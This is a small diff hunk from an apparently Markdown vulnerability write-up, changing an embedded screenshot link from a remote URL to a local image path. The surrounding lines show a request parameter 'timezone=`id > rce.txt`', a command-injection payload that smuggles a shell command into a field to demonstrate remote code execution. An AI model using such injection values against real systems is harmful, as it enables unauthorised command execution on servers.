@@ -20,7 +20,7 @@ User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15
 timezone=`id > rce.txt`
 ```
 
-![image-20240820204404636](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202408202044765.png)
+![image-20240820204404636](images/Q0iJ7202408202044765.png)
 
 
 
